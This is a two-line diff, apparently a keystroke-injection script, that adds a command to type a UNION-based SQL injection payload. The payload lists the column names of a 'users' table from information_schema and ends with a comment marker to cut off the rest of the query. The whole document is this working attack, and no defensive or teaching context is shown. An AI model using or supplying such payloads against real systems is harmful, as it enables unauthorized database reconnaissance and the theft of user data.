@@ -1,0 +1,2 @@
+REM note space after dashes "-- "
+STRING ' UNION SELECT NULL, column_name FROM information_schema.columns WHERE table_name='users'-- 
